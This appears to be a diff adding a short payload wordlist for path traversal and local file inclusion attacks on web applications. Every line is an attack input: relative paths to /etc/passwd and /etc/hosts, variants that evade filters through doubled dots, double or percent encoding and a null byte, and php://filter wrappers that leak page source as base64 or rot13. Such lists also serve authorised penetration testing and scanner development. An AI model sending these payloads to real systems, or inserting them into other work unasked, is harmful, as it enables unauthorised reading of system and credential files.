@@ -1,0 +1,10 @@
+../../../../etc/passwd
+../../../../etc/hosts
+../../../../../../etc/passwd
+....//....//....//etc/passwd
+....//....//....//etc/hosts
+php://filter/convert.base64-encode/resource=index
+php://filter/read=string.rot13/resource=index
+/etc/passwd%00
+..%252f..%252f..%252fetc/passwd
+%2e%2e/%2e%2e/%2e%2e/etc/passwd
